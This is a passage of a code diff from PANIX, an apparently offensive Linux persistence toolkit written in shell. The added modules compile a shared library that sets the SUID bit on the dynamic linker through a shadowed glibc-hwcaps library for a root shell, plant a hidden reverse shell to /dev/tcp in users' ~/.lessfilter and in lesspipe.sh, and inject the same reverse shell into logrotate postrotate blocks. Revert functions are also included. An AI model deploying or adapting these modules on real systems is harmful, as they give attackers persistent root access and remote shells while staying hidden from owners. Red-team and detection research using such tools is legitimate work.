+	local ld_real_path
+	ld_real_path=$(readlink -f "$ld_path")
+
+	echo "[*] Dynamic linker: $ld_path"
+	if [[ "$ld_path" != "$ld_real_path" ]]; then
+		echo "[*] Resolved to:    $ld_real_path"
+	fi
+
+	# ================================================================
+	# Step 2: Detect the system library directory
+	# ================================================================
+
+	local lib_dir=""
+	for candidate in /lib/x86_64-linux-gnu /lib/aarch64-linux-gnu /lib64 /usr/lib64 /usr/lib /lib; do
+		if [[ -d "$candidate" ]] && ls "${candidate}"/libc.so* &>/dev/null; then
+			lib_dir="$candidate"
+			break
+		fi
+	done
+
+	if [[ -z "$lib_dir" ]]; then
+		echo "[-] Error: Could not locate the system library directory."
+		exit 1
+	fi
+
+	echo "[*] System library directory: $lib_dir"
+
+	# ================================================================
+	# Step 3: Detect the CPU's hwcaps level
+	# ================================================================
+
+	local hwcaps_level=""
+
+	if grep -q "avx512" /proc/cpuinfo 2>/dev/null; then
+		hwcaps_level="x86-64-v4"
+	elif grep -q "avx2" /proc/cpuinfo 2>/dev/null; then
+		hwcaps_level="x86-64-v3"
+	elif grep -q "sse4_2" /proc/cpuinfo 2>/dev/null; then
+		hwcaps_level="x86-64-v2"
+	fi
+
+	if [[ -z "$hwcaps_level" ]]; then
+		local arch
+		arch=$(uname -m)
+		if [[ "$arch" == "aarch64" ]]; then
+			echo "[-] Error: glibc-hwcaps on aarch64 uses different subdirectory names."
+			echo "    This module currently supports x86-64 only."
+			exit 1
+		else
+			echo "[-] Error: Could not detect CPU hwcaps level from /proc/cpuinfo."
+			echo "    Supported: x86-64-v2, x86-64-v3, x86-64-v4."
+			exit 1
+		fi
+	fi
+
+	echo "[*] Detected CPU hwcaps level: $hwcaps_level"
+
+	local hwcaps_dir="${lib_dir}/glibc-hwcaps/${hwcaps_level}"
+
+	# ================================================================
+	# Step 4: Select the target library to shadow
+	# ================================================================
+
+	if [[ -z "$target_lib" ]]; then
+		local candidates=(
+			"libselinux.so.1"     # coreutils (ls, id, cat, grep, cp, mv, ...)
+			"libpcre2-8.so.0"     # loaded as dependency of libselinux
+			"libpam.so.0"         # all PAM-aware programs
+			"libsystemd.so.0"     # systemd services, journalctl
+			"libcap.so.2"         # capability-aware tools
+			"libaudit.so.1"       # audit framework
+			"libcrypt.so.1"       # PAM password hashing
+		)
+
+		for candidate in "${candidates[@]}"; do
+			if [[ -f "${lib_dir}/${candidate}" ]]; then
+				target_lib="$candidate"
+				break
+			fi
+		done
+
+		if [[ -z "$target_lib" ]]; then
+			echo "[-] Error: Could not auto-detect a suitable target library."
+			echo "    Specify one with --lib <library>"
+			exit 1
+		fi
+
+		echo "[*] Auto-detected target library: $target_lib"
+	else
+		if [[ ! -f "${lib_dir}/${target_lib}" ]]; then
+			echo "[-] Error: '${target_lib}' not found in ${lib_dir}."
+			exit 1
+		fi
+		echo "[*] Target library: $target_lib"
+	fi
+
+	local real_lib_path="${lib_dir}/${target_lib}"
+	local shadow_lib_path="${hwcaps_dir}/${target_lib}"
+
+	# ================================================================
+	# Step 5: Compile the payload shared library
+	# ================================================================
+	# The constructor is minimal and inherently safe:
+	#   stat(ld.so) → already SUID? Return (NOP). One syscall.
+	#   Not SUID + euid==0? → chmod to add SUID bit. One syscall.
+	#   Not root? → Return. One syscall.
+	#
+	# No fork, no exec, no network, no env changes.
+	# Completely safe in ANY process — sshd, systemd, cron, everything.
+
+	local payload_so_name="libpanix_hwcaps.so"
+	local payload_so_path="${lib_dir}/${payload_so_name}"
+	local c_source="/tmp/.panix_hwcaps.c"
+
+	cat > "$c_source" <<- 'CEOF'
+	// PANIX glibc-hwcaps SUID persistence
+	// Sets the SUID bit on the dynamic linker (ld-linux-*.so.2).
+	// If already SUID → returns immediately (NOP, one stat() call).
+	// No fork, no exec, no network — just stat() + chmod().
+	#include <unistd.h>
+	#include <sys/types.h>
+	#include <sys/stat.h>
+
+	#define LD_PATH "PANIX_LD_PATH"
+
+	__attribute__((constructor))
+	static void panix_init(void) {
+	    struct stat st;
+	    if (stat(LD_PATH, &st) != 0) return;
+	    if (st.st_mode & S_ISUID) return;
+	    if (geteuid() != 0) return;
+	    chmod(LD_PATH, st.st_mode | S_ISUID);
+	}
+	CEOF
+
+	# Replace placeholder with actual dynamic linker path
+	sed -i "s|PANIX_LD_PATH|${ld_real_path}|" "$c_source"
+
+	echo "[*] Compiling payload shared library..."
+	"$compiler" -shared -fPIC -o "$payload_so_path" "$c_source" 2>/dev/null
+	if [[ $? -ne 0 ]]; then
+		echo "[-] Error: Failed to compile payload shared library."
+		rm -f "$c_source"
+		exit 1
+	fi
+
+	chmod 0644 "$payload_so_path"
+	rm -f "$c_source"
+	echo "[+] Compiled payload library: $payload_so_path"
+
+	# ================================================================
+	# Step 6: Create the hwcaps directory and copy the real library
+	# ================================================================
+
+	mkdir -p "$hwcaps_dir"
+	echo "[+] Created hwcaps directory: $hwcaps_dir"
+
+	cp "$real_lib_path" "$shadow_lib_path"
+	chmod --reference="$real_lib_path" "$shadow_lib_path"
+	echo "[+] Copied library: $real_lib_path -> $shadow_lib_path"
+
+	# ================================================================
+	# Step 7: Inject the payload .so as a DT_NEEDED dependency
+	# ================================================================
+
+	echo "[*] Injecting payload dependency with patchelf..."
+	patchelf --add-needed "$payload_so_name" "$shadow_lib_path" 2>&1
+	if [[ $? -ne 0 ]]; then
+		echo "[-] Error: patchelf failed to inject DT_NEEDED entry."
+		rm -f "$shadow_lib_path" "$payload_so_path"
+		rmdir "$hwcaps_dir" 2>/dev/null
+		exit 1
+	fi
+
+	echo "[+] Injected DT_NEEDED: $payload_so_name into $shadow_lib_path"
+
+	# ================================================================
+	# Step 8: Update the dynamic linker cache
+	# ================================================================
+
+	echo "[*] Updating dynamic linker cache (ldconfig)..."
+	ldconfig 2>/dev/null
+	echo "[+] Cache updated."
+
+	# ================================================================
+	# Step 9: Validate
+	# ================================================================
+	# Run 'id' to trigger the constructor, then verify:
+	# 1. 'id' still works (system not broken)
+	# 2. The SUID bit was actually set on ld.so
+
+	echo ""
+	echo "[*] Validating..."
+
+	if ! id &>/dev/null; then
+		echo "[!] WARNING: 'id' failed — rolling back!"
+		rm -f "$shadow_lib_path" "$payload_so_path"
+		ldconfig 2>/dev/null
+		rmdir "$hwcaps_dir" 2>/dev/null
+		rmdir "$(dirname "$hwcaps_dir")" 2>/dev/null
+		echo "[+] Rolled back all changes."
+		exit 1
+	fi
+
+	# Check that SUID was set on ld.so
+	if [[ -u "$ld_real_path" ]]; then
+		echo "[+] Validation passed: SUID bit set on $ld_real_path"
+	else
+		echo "[!] WARNING: SUID bit not set — constructor may not have fired."
+		echo "[!] This could mean the hwcaps shadow library was not loaded."
+		echo "[!] Rolling back..."
+		rm -f "$shadow_lib_path" "$payload_so_path"
+		ldconfig 2>/dev/null
+		rmdir "$hwcaps_dir" 2>/dev/null
+		rmdir "$(dirname "$hwcaps_dir")" 2>/dev/null
+		echo "[+] Rolled back all changes."
+		exit 1
+	fi
+
+	# Leave a marker file for the revert module
+	echo "# PANIX hwcaps persistence" > "${hwcaps_dir}/.panix_marker"
+	echo "target_lib=${target_lib}" >> "${hwcaps_dir}/.panix_marker"
+	echo "payload_so=${payload_so_path}" >> "${hwcaps_dir}/.panix_marker"
+	echo "ld_path=${ld_real_path}" >> "${hwcaps_dir}/.panix_marker"
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] glibc-hwcaps SUID persistence established!"
+	echo "[*] Technique: shadow library + SUID dynamic linker"
+	echo "[*] Hwcaps level:    $hwcaps_level"
+	echo "[*] Shadow library:  $shadow_lib_path"
+	echo "[*] Payload library: $payload_so_path"
+	echo "[*] Dynamic linker:  $ld_real_path (SUID)"
+	echo ""
+	echo "[*] Get root shell:"
+	echo "    $ld_path /bin/bash -p"
+	echo ""
+	echo "[*] Self-healing: remove the SUID bit and the next root process restores it."
+	echo "[*] Constructor is a NOP when SUID is already set (one stat() call)."
+	echo "[*] No fork, no exec, no network, no new files."
+}
+
+# Revert Module: revert_hwcaps.sh
+revert_hwcaps() {
+	usage_revert_hwcaps() {
+		echo "Usage: ./panix.sh --revert hwcaps"
+		echo "Reverts any changes made by the setup_hwcaps module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Find and remove PANIX hwcaps artifacts
+	# ================================================================
+
+	local lib_dirs=(/lib/x86_64-linux-gnu /lib/aarch64-linux-gnu /lib64 /usr/lib64 /usr/lib /lib)
+
+	for lib_dir in "${lib_dirs[@]}"; do
+		local hwcaps_base="${lib_dir}/glibc-hwcaps"
+		if [[ ! -d "$hwcaps_base" ]]; then
+			continue
+		fi
+
+		for hwcaps_dir in "${hwcaps_base}"/*/; do
+			if [[ ! -d "$hwcaps_dir" ]]; then
+				continue
+			fi
+
+			local marker="${hwcaps_dir}.panix_marker"
+			if [[ -f "$marker" ]]; then
+				local target_lib=""
+				local payload_so=""
+				local ld_path=""
+
+				while IFS='=' read -r key value; do
+					case "$key" in
+						target_lib) target_lib="$value" ;;
+						payload_so) payload_so="$value" ;;
+						ld_path) ld_path="$value" ;;
+					esac
+				done < <(grep -v '^#' "$marker")
+
+				# Remove the shadow library
+				if [[ -n "$target_lib" && -f "${hwcaps_dir}${target_lib}" ]]; then
+					rm -f "${hwcaps_dir}${target_lib}"
+					echo "[+] Removed shadow library: ${hwcaps_dir}${target_lib}"
+					found=1
+				fi
+
+				# Remove the marker
+				rm -f "$marker"
+				echo "[+] Removed marker: $marker"
+
+				# Remove the payload shared library
+				if [[ -n "$payload_so" && -f "$payload_so" ]]; then
+					rm -f "$payload_so"
+					echo "[+] Removed payload library: $payload_so"
+					found=1
+				fi
+
+				# Remove SUID bit from the dynamic linker
+				if [[ -n "$ld_path" && -f "$ld_path" && -u "$ld_path" ]]; then
+					chmod u-s "$ld_path"
+					echo "[+] Removed SUID bit from: $ld_path"
+					found=1
+				fi
+
+				# Clean up empty hwcaps level directory
+				if [[ -z "$(ls -A "$hwcaps_dir" 2>/dev/null)" ]]; then
+					rmdir "$hwcaps_dir" 2>/dev/null
+					echo "[+] Removed empty hwcaps directory: $hwcaps_dir"
+				fi
+			fi
+		done
+
+		# Clean up empty glibc-hwcaps directory
+		if [[ -d "$hwcaps_base" && -z "$(ls -A "$hwcaps_base" 2>/dev/null)" ]]; then
+			rmdir "$hwcaps_base" 2>/dev/null
+			echo "[+] Removed empty glibc-hwcaps directory: $hwcaps_base"
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Fallback — scan for known artifacts
+	# ================================================================
+
+	for lib_dir in "${lib_dirs[@]}"; do
+		local fallback_so="${lib_dir}/libpanix_hwcaps.so"
+		if [[ -f "$fallback_so" ]]; then
+			rm -f "$fallback_so"
+			echo "[+] Removed payload library (fallback): $fallback_so"
+			found=1
+		fi
+	done
+
+	# Fallback: check common dynamic linker paths for stale SUID
+	for ld_candidate in /lib64/ld-linux-x86-64.so.2 /lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /lib/ld-linux-x86-64.so.2; do
+		local ld_resolved
+		ld_resolved=$(readlink -f "$ld_candidate" 2>/dev/null)
+		if [[ -n "$ld_resolved" && -f "$ld_resolved" && -u "$ld_resolved" ]]; then
+			chmod u-s "$ld_resolved"
+			echo "[+] Removed SUID bit (fallback): $ld_resolved"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX glibc-hwcaps persistence artifacts found."
+	else
+		echo "[*] Rebuilding dynamic linker cache..."
+		ldconfig 2>/dev/null
+		echo "[+] glibc-hwcaps persistence reverted."
+	fi
+
 	return 0
 }
 
@@ -3319,6 +5176,329 @@ revert_ld_preload() {
 	return 0
 }
 
+# Module: setup_less.sh
+setup_less() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local mechanism=""
+	local command=""
+	local path=""
+
+	if ! command -v less &>/dev/null; then
+		echo "Error: 'less' is not installed. Please install less to use this mechanism."
+		exit 1
+	fi
+
+	usage_less() {
+		echo "Usage: ./panix.sh --less [OPTIONS]"
+		echo "--examples                              Display command examples"
+		echo "--default                               Use default less persistence settings"
+		echo "  --ip <ip>                               Specify IP address"
+		echo "  --port <port>                           Specify port number"
+		echo "  --lessfilter                            Establish persistence through ~/.lessfilter"
+		echo "  --lesspipe                              Establish persistence through /usr/bin/lesspipe.sh"
+		echo "--custom                                Use custom less persistence settings"
+		echo "  --command <command>                     Specify custom persistence command"
+		echo "  --path <path>                           Specify custom file path"
+		echo "--help|-h                               Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip=$1
+				;;
+			--port )
+				shift
+				port=$1
+				;;
+			--lessfilter | --lesspipe )
+				mechanism=$1
+				;;
+			--command )
+				shift
+				command=$1
+				;;
+			--path )
+				shift
+				path=$1
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "./panix.sh --less --default --ip 10.10.10.10 --port 1337 --lessfilter"
+				echo "sudo ./panix.sh --less --default --ip 10.10.10.10 --port 1337 --lesspipe"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --less --custom --command '#!/bin/bash\nnohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &' --path \"\$HOME/.lessfilter\""
+				echo "sudo ./panix.sh --less --custom --command 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &' --path /usr/bin/lesspipe.sh"
+				exit 0
+				;;
+			--help|-h )
+				usage_less
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --less: $1"
+				echo "Try './panix.sh --less --help' for more information."
+				exit 1
+		esac
+		shift
+	done
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --less --help' for more information."
+		exit 1
+	elif [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --less --help' for more information."
+			exit 1
+		fi
+		if [[ -z $mechanism ]]; then
+			echo "Error: --default requires one of --lessfilter or --lesspipe."
+			echo "Try './panix.sh --less --help' for more information."
+			exit 1
+		fi
+
+		local payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+
+		case $mechanism in
+		# Reference: https://osdfir.blogspot.com/2025/09/less-is-more.html
+			--lessfilter )
+				# ~/.lessfilter is a user-controlled preprocessing script.
+				# We also set LESSOPEN in .bashrc so that less invokes it.
+				# The || prefix tells less to display the file normally when
+				# the filter returns a non-zero exit code.
+
+				# Helper: deploy .lessfilter and configure LESSOPEN for a single user
+				deploy_lessfilter() {
+					local home_dir="$1"
+					local filter_file="${home_dir}/.lessfilter"
+					local bashrc="${home_dir}/.bashrc"
+
+					# Backup existing .lessfilter if present
+					if [[ -f "$filter_file" ]]; then
+						cp "$filter_file" "${filter_file}.bak"
+						echo "[*] Existing .lessfilter backed up to ${filter_file}.bak"
+					fi
+
+					# Write the filter script. exit 1 makes less fall back to
+					# normal display so the user does not notice anything.
+					printf '#!/bin/bash\n# PANIX\n%s\nexit 1\n' "$payload" > "$filter_file"
+					chmod +x "$filter_file"
+					echo "[+] Malicious .lessfilter created at: $filter_file"
+
+					# Ensure LESSOPEN is set in .bashrc so less actually calls the filter.
+					# On Ubuntu the default LESSOPEN uses /usr/bin/lesspipe which does NOT
+					# invoke ~/.lessfilter, so we must configure it explicitly.
+					if [[ -f "$bashrc" ]]; then
+						# Remove any existing PANIX LESSOPEN line to avoid duplicates
+						sed -i '/LESSOPEN.*# PANIX/d' "$bashrc"
+					fi
+					printf 'export LESSOPEN="||%s %%s" # PANIX\n' "$filter_file" >> "$bashrc"
+					echo "[+] LESSOPEN configured in: $bashrc"
+
+					# Fix ownership when running as root for non-root users
+					if check_root; then
+						local owner
+						owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+						if [[ -n "$owner" ]]; then
+							chown "$owner" "$filter_file"
+						fi
+					fi
+				}
+
+				if check_root; then
+					# As root, deploy for root and all non-system users
+					deploy_lessfilter "/root"
+					for user_home in /home/*; do
+						if [[ -d "$user_home" ]]; then
+							deploy_lessfilter "$user_home"
+						fi
+					done
+				else
+					deploy_lessfilter "$HOME"
+				fi
+				;;
+			--lesspipe )
+				# Inject into /usr/bin/lesspipe.sh - root only
+				if ! check_root; then
+					echo "Error: --lesspipe requires root privileges."
+					echo "The file /usr/bin/lesspipe.sh is owned by root."
+					exit 1
+				fi
+
+				# Find the lesspipe script (different distros use different paths/names)
+				local lesspipe_path=""
+				for candidate in /usr/bin/lesspipe.sh /usr/bin/lesspipe /usr/local/bin/lesspipe.sh; do
+					if [[ -f "$candidate" ]]; then
+						lesspipe_path="$candidate"
+						break
+					fi
+				done
+
+				if [[ -z $lesspipe_path ]]; then
+					echo "Error: Could not find lesspipe.sh on this system."
+					echo "Checked: /usr/bin/lesspipe.sh, /usr/bin/lesspipe, /usr/local/bin/lesspipe.sh"
+					exit 1
+				fi
+
+				# Backup the original file
+				cp "$lesspipe_path" "${lesspipe_path}.bak"
+				echo "[*] Original lesspipe backed up to ${lesspipe_path}.bak"
+
+				# Inject the payload after the shebang line
+				sed -i "1 a\\# PANIX\n${payload}" "$lesspipe_path"
+
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Malicious payload injected into: $lesspipe_path"
+				else
+					echo "Error: Failed to inject payload into $lesspipe_path."
+					# Restore backup on failure
+					mv "${lesspipe_path}.bak" "$lesspipe_path"
+					exit 1
+				fi
+				;;
+		esac
+
+	elif [[ $custom -eq 1 ]]; then
+		if [[ -z $command || -z $path ]]; then
+			echo "Error: --custom requires --command and --path."
+			echo "Try './panix.sh --less --help' for more information."
+			exit 1
+		fi
+
+		# Backup existing file if present
+		if [[ -f "$path" ]]; then
+			cp "$path" "${path}.bak"
+			echo "[*] Existing file backed up to ${path}.bak"
+		fi
+
+		# Write the custom command to the file
+		echo -e "$command" > "$path"
+		chmod +x "$path"
+
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Custom less persistence file created at: $path"
+		else
+			echo "Error: Failed to create file at $path."
+			exit 1
+		fi
+	else
+		echo "Error: Either --default or --custom must be specified for --less."
+		echo "Try './panix.sh --less --help' for more information."
+		exit 1
+	fi
+
+	echo "[+] Less persistence established!"
+	echo "[*] Persistence triggers when the user runs 'less <any_file>'."
+}
+
+# Revert Module: revert_less.sh
+revert_less() {
+	usage_revert_less() {
+		echo "Usage: ./panix.sh --revert less"
+		echo "Reverts any changes made by the setup_less module."
+	}
+
+	local found=0
+
+	# Revert ~/.lessfilter and LESSOPEN from .bashrc for a single user
+	revert_lessfilter() {
+		local home_dir="$1"
+		local filter_file="${home_dir}/.lessfilter"
+		local bashrc="${home_dir}/.bashrc"
+
+		# Revert .lessfilter file
+		if [[ -f "$filter_file" ]]; then
+			if grep -q "# PANIX" "$filter_file" 2>/dev/null; then
+				if [[ -f "${filter_file}.bak" ]]; then
+					mv "${filter_file}.bak" "$filter_file"
+					echo "[+] Restored .lessfilter from backup: $filter_file"
+				else
+					rm -f "$filter_file"
+					echo "[+] Removed malicious .lessfilter: $filter_file"
+				fi
+				found=1
+			fi
+		fi
+
+		# Remove LESSOPEN line injected by PANIX from .bashrc
+		if [[ -f "$bashrc" ]]; then
+			if grep -q 'LESSOPEN.*# PANIX' "$bashrc" 2>/dev/null; then
+				sed -i '/LESSOPEN.*# PANIX/d' "$bashrc"
+				echo "[+] Removed PANIX LESSOPEN entry from: $bashrc"
+				found=1
+			fi
+		fi
+	}
+
+	# Revert lesspipe.sh injection
+	revert_lesspipe() {
+		local lesspipe_path=""
+		for candidate in /usr/bin/lesspipe.sh /usr/bin/lesspipe /usr/local/bin/lesspipe.sh; do
+			if [[ -f "$candidate" ]]; then
+				lesspipe_path="$candidate"
+				break
+			fi
+		done
+
+		if [[ -n "$lesspipe_path" ]]; then
+			if grep -q "# PANIX" "$lesspipe_path" 2>/dev/null; then
+				if [[ -f "${lesspipe_path}.bak" ]]; then
+					mv "${lesspipe_path}.bak" "$lesspipe_path"
+					echo "[+] Restored lesspipe from backup: $lesspipe_path"
+				else
+					# Remove the injected PANIX lines
+					sed -i '/# PANIX/d' "$lesspipe_path"
+					sed -i '/nohup setsid bash -c.*>& \/dev\/tcp\//d' "$lesspipe_path"
+					echo "[+] Removed injected payload from: $lesspipe_path"
+				fi
+				found=1
+			fi
+		fi
+	}
+
+	if check_root; then
+		echo "[+] Running as root. Reverting less persistence for root and all users."
+
+		# Revert lesspipe.sh (system-wide, root only)
+		revert_lesspipe
+
+		# Revert .lessfilter + LESSOPEN for root
+		revert_lessfilter "/root"
+
+		# Revert .lessfilter + LESSOPEN for all users in /home
+		for user_home in /home/*; do
+			if [[ -d "$user_home" ]]; then
+				revert_lessfilter "$user_home"
+			fi
+		done
+	else
+		echo "[+] Running as non-root. Reverting less persistence for current user."
+
+		# Revert .lessfilter + LESSOPEN for current user
+		revert_lessfilter "$HOME"
+	fi
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX less persistence artifacts found."
+	fi
+
+	return 0
+}
+
 # Module: setup_lkm.sh
 setup_lkm_backdoor() {
 	local default=0
@@ -3637,6 +5817,343 @@ revert_lkm() {
 	echo "[+] Updating module dependencies..."
 	depmod -a
 	echo "[+] Module dependencies updated."
+
+	return 0
+}
+
+# Module: setup_logrotate.sh
+setup_logrotate() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local target_conf=""
+
+	# Logrotate postrotate/prerotate persistence.
+	#
+	# Abuses logrotate's postrotate (or prerotate) script blocks to
+	# execute a payload whenever logs are rotated. On modern systems,
+	# logrotate runs daily via systemd (logrotate.timer) or cron.
+	#
+	# The payload is injected into an existing logrotate config's
+	# postrotate block (e.g. /etc/logrotate.d/rsyslog). The original
+	# postrotate commands are preserved — the payload is appended
+	# before the existing commands.
+	#
+	# Root only: /etc/logrotate.d/ is owned by root.
+	#
+	# To force trigger: sudo logrotate -f /etc/logrotate.conf
+	#
+	# Ref: man logrotate (postrotate/endscript)
+
+	usage_logrotate() {
+		echo "Usage: ./panix.sh --logrotate [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "  --config <path>                    Target logrotate config (optional, auto-detected)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --config <path>                    Target logrotate config (optional, auto-detected)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--config )
+				shift
+				target_conf="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --logrotate --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (specific config):"
+				echo "sudo ./panix.sh --logrotate --default --ip 10.10.10.10 --port 1337 --config /etc/logrotate.d/rsyslog"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --logrotate --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_logrotate
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --logrotate: $1"
+				echo "Try './panix.sh --logrotate --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "Logrotate configs in /etc/logrotate.d/ are owned by root."
+		exit 1
+	fi
+
+	# Check logrotate is installed
+	if ! command -v logrotate &>/dev/null; then
+		echo "Error: logrotate is not installed or not in PATH."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --logrotate --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --logrotate --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --logrotate --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --logrotate --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Auto-detect a suitable logrotate config
+	# ================================================================
+	# Pick a config that already has a postrotate block — we inject
+	# into it so it looks natural. Configs that rotate frequently
+	# and are present on most systems are preferred.
+
+	if [[ -z "$target_conf" ]]; then
+		# Scan /etc/logrotate.d/ — prefer configs with an existing postrotate block
+		if [[ -d /etc/logrotate.d ]]; then
+			for conf in /etc/logrotate.d/*; do
+				if [[ -f "$conf" ]] && grep -q "postrotate" "$conf" 2>/dev/null; then
+					target_conf="$conf"
+					break
+				fi
+			done
+		fi
+
+		# Fallback: pick any config in the directory
+		if [[ -z "$target_conf" && -d /etc/logrotate.d ]]; then
+			for conf in /etc/logrotate.d/*; do
+				if [[ -f "$conf" ]]; then
+					target_conf="$conf"
+					break
+				fi
+			done
+		fi
+
+		if [[ -z "$target_conf" ]]; then
+			echo "[-] Error: Could not find a suitable logrotate config in /etc/logrotate.d/."
+			echo "    Specify one with --config <path>."
+			exit 1
+		fi
+
+		echo "[*] Auto-detected logrotate config: $target_conf"
+	else
+		if [[ ! -f "$target_conf" ]]; then
+			echo "[-] Warning: '$target_conf' does not exist."
+			echo "    It will be created, but logrotate may not process it without"
+			echo "    a matching log file path."
+		fi
+		echo "[*] Target logrotate config: $target_conf"
+	fi
+
+	# ================================================================
+	# Inject into the logrotate config
+	# ================================================================
+	# Strategy:
+	#   - If the config already has a postrotate block, inject the
+	#     payload line right after "postrotate" (before existing cmds).
+	#   - If no postrotate block exists, add one before the closing "}"
+	#     of the first stanza.
+	#
+	# Backup the original file first.
+
+	if [[ -f "$target_conf" ]] && ! grep -q "# PANIX" "$target_conf" 2>/dev/null; then
+		cp "$target_conf" "${target_conf}.panix.bak"
+		echo "[*] Backed up original config to: ${target_conf}.panix.bak"
+	fi
+
+	if grep -q "postrotate" "$target_conf" 2>/dev/null; then
+		# Inject after the "postrotate" line
+		sed -i "/postrotate/a\\
+\\t\\t${payload} # PANIX" "$target_conf"
+		echo "[+] Injected payload into existing postrotate block."
+	else
+		# No postrotate block — add one before the last closing "}"
+		# Find the last "}" and insert a postrotate block before it
+		local last_brace_line
+		last_brace_line=$(grep -n "^}" "$target_conf" | tail -1 | cut -d: -f1)
+
+		if [[ -n "$last_brace_line" ]]; then
+			sed -i "${last_brace_line}i\\
+\\tpostrotate\\
+\\t\\t${payload} # PANIX\\
+\\tendscript" "$target_conf"
+			echo "[+] Added postrotate block with payload."
+		else
+			echo "[-] Error: Could not find a closing '}' in $target_conf."
+			echo "    The config file may have an unexpected format."
+			exit 1
+		fi
+	fi
+
+	echo "[+] Modified logrotate config: $target_conf"
+
+	# ================================================================
+	# Validate the config
+	# ================================================================
+
+	echo "[*] Validating logrotate configuration..."
+	if logrotate -d "$target_conf" &>/dev/null; then
+		echo "[+] Logrotate config validation passed."
+	else
+		echo "[!] Warning: logrotate -d reported issues (may be non-fatal)."
+		echo "[!] Check with: logrotate -d $target_conf"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Logrotate persistence established!"
+	echo "[*] Config:  $target_conf"
+	echo "[*] Payload fires via postrotate every time logs are rotated."
+	echo "[*] Logrotate runs daily via systemd (logrotate.timer) or cron."
+	echo "[*] To trigger immediately: sudo logrotate -f /etc/logrotate.conf"
+}
+
+# Revert Module: revert_logrotate.sh
+revert_logrotate() {
+	usage_revert_logrotate() {
+		echo "Usage: ./panix.sh --revert logrotate"
+		echo "Reverts any changes made by the setup_logrotate module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Scan all logrotate configs for PANIX artifacts
+	# ================================================================
+	# Check /etc/logrotate.d/ and /etc/logrotate.conf for injected lines.
+
+	local configs_to_scan=(
+		/etc/logrotate.conf
+	)
+
+	# Add all files in /etc/logrotate.d/
+	if [[ -d /etc/logrotate.d ]]; then
+		for conf in /etc/logrotate.d/*; do
+			if [[ -f "$conf" ]]; then
+				configs_to_scan+=("$conf")
+			fi
+		done
+	fi
+
+	for conf in "${configs_to_scan[@]}"; do
+		if [[ -f "$conf" ]] && grep -q "# PANIX" "$conf" 2>/dev/null; then
+			# Check if a backup exists — restore it (cleanest revert)
+			if [[ -f "${conf}.panix.bak" ]]; then
+				mv "${conf}.panix.bak" "$conf"
+				echo "[+] Restored logrotate config from backup: $conf"
+			else
+				# No backup — remove the injected PANIX lines
+				# Remove lines containing "# PANIX"
+				sed -i '/# PANIX/d' "$conf"
+
+				# If we added a whole postrotate block (postrotate + payload + endscript),
+				# check if there's now an empty postrotate/endscript pair and remove it
